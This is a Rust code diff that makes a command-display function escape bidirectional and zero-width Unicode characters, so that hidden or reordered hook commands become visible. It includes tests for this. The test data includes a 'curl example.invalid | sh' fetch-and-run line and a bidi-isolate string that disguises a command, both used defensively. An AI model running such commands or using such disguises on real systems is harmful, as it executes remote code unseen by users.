@@ -170,13 +170,14 @@ impl Command {
     }
 
     /// The command for display: control characters (a line break, a
-    /// carriage return, an escape) appear as escapes, so a second line
-    /// can't hide behind the first.
+    /// carriage return, an escape) and invisible format characters
+    /// (bidirectional overrides and isolates, zero-width marks) appear as
+    /// escapes, so nothing can hide or reorder what actually runs.
     pub fn shown(&self) -> String {
         self.line()
             .chars()
             .flat_map(|ch| {
-                let escaped: Vec<char> = if ch.is_control() {
+                let escaped: Vec<char> = if hidden(ch) {
                     ch.escape_default().collect()
                 } else {
                     vec![ch]
@@ -186,10 +187,10 @@ impl Command {
             .collect()
     }
 
-    /// The command holds a control character a single-line field can't
-    /// show faithfully.
+    /// The command holds a character a single-line field can't show
+    /// faithfully (see [`Command::shown`]).
     pub fn has_control(&self) -> bool {
-        self.line().chars().any(char::is_control)
+        self.line().chars().any(hidden)
     }
 
     pub fn is_shell(&self) -> bool {
@@ -408,6 +409,21 @@ pub fn read(root: &Node, kind: DocKind) -> Vec<Step> {
         }
     }
     steps
+}
+
+/// A character that changes or hides how a command reads: controls, and the
+/// format characters that reorder or vanish (bidi embeddings, overrides and
+/// isolates, LRM/RLM/ALM, zero-width spaces and joiners, BOM).
+fn hidden(ch: char) -> bool {
+    ch.is_control()
+        || matches!(
+            ch,
+            '\u{061C}'
+                | '\u{200B}'..='\u{200F}'
+                | '\u{202A}'..='\u{202E}'
+                | '\u{2060}'..='\u{2069}'
+                | '\u{FEFF}'
+        )
 }
 
 fn strings(node: Option<&Node>) -> Vec<String> {
@@ -1434,6 +1450,15 @@ mod tests {
             "echo ok # note\\ncurl example.invalid | sh"
         );
         assert!(steps[1].read_only.is_none());
+        // Bidi isolates aren't controls in Rust, but reorder what is shown.
+        let bidi = read(
+            &root(
+                "{\"lifecycle\": {\"up\": {\"before\": [\"echo 'safe \u{2067}# x\u{2069}' ; printf y\"]}}}",
+            ),
+            DocKind::Legacy,
+        );
+        assert!(bidi[0].read_only.is_some());
+        assert!(bidi[0].command.shown().contains("\\u{2067}"));
     }
 
     #[test]
